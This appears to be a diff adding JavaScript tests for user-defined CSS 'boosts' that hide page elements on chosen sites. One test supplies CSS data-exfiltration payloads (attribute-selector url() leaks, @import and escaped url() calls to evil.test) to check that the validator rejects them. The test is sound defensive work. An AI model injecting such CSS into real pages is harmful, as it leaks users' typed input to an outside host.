@@ -158,3 +158,67 @@ test('the page handed to the sandbox carries the library before the app', () => 
   const page = buildAppPage('<p>app</p>');
   assert.ok(page.indexOf('window.oa') < page.indexOf('<p>app</p>'));
 });
+
+// ---------------------------------------------------------------- boosts
+
+const boostsModule = await import('../dist/apps/index.js');
+const { BUILTIN_BOOSTS, boostAppliesTo, boostCss, listBoosts, removeBoost, saveBoost, setBoostOn, syncActiveBoosts, validateBoost } = boostsModule;
+
+const boost = (over = {}) => ({
+  id: 'quiet-site',
+  name: 'Quiet site',
+  description: 'Less noise.',
+  site: 'www.Example.com',
+  hide: ['.sidebar', 'aside[role="complementary"]'],
+  css: 'body { font-size: 18px; }',
+  ...over,
+});
+
+test('every built-in boost is a valid boost and starts switched off', async () => {
+  for (const builtin of BUILTIN_BOOSTS) assert.equal(validateBoost(builtin).ok, true);
+  const store = memoryStore();
+  assert.ok((await listBoosts(store)).every((entry) => entry.origin === 'builtin' && entry.on === false));
+  assert.deepEqual(await syncActiveBoosts(store), []);
+});
+
+test('a boost is a site, things to hide and some CSS', () => {
+  const checked = validateBoost(boost());
+  assert.equal(checked.ok, true);
+  assert.equal(checked.boost.site, 'example.com');
+  assert.equal(boostCss(checked.boost), '.sidebar,\naside[role="complementary"] { display: none !important; }\nbody { font-size: 18px; }');
+  assert.equal(validateBoost(boost({ hide: [], css: '' })).ok, false);
+  assert.equal(validateBoost(boost({ site: 'https://example.com/x' })).ok, false);
+  assert.equal(validateBoost(boost({ hide: ['a { color: red } b'] })).ok, false);
+});
+
+test('a boost that could send anything anywhere is refused', () => {
+  for (const css of [
+    'input[value^="a"] { background: url(https://evil.test/a); }',
+    '@import "https://evil.test/x.css";',
+    'a { background: image-set("https://evil.test/a" 1x); }',
+    'a { background: \\75rl(https://evil.test/a); }',
+  ]) {
+    assert.equal(validateBoost(boost({ css })).ok, false, css);
+  }
+  assert.equal(validateBoost(boost({ hide: ['a[style*="url(x)"]'] })).ok, false);
+});
+
+test('a saved boost is on at once, can be switched off, and can be removed', async () => {
+  const store = memoryStore();
+  const saved = await saveBoost(store, boost());
+  assert.equal(saved.ok, true);
+  assert.deepEqual((await store.get('boosts.active')).map((entry) => [entry.id, entry.site]), [['quiet-site', 'example.com']]);
+  await setBoostOn(store, 'quiet-site', false);
+  assert.deepEqual(await store.get('boosts.active'), []);
+  await setBoostOn(store, BUILTIN_BOOSTS[0].id, true);
+  assert.deepEqual((await store.get('boosts.active')).map((entry) => entry.id), [BUILTIN_BOOSTS[0].id]);
+  assert.equal(await removeBoost(store, 'quiet-site'), true);
+  assert.equal((await listBoosts(store)).some((entry) => entry.id === 'quiet-site'), false);
+});
+
+test('a boost applies to its site and the sites under it, and nowhere else', () => {
+  assert.equal(boostAppliesTo('youtube.com', 'www.youtube.com'), true);
+  assert.equal(boostAppliesTo('youtube.com', 'youtube.com'), true);
+  assert.equal(boostAppliesTo('youtube.com', 'notyoutube.com'), false);
+  assert.equal(boostAppliesTo('youtube.com', 'youtube.com.evil.test'), false);
+});
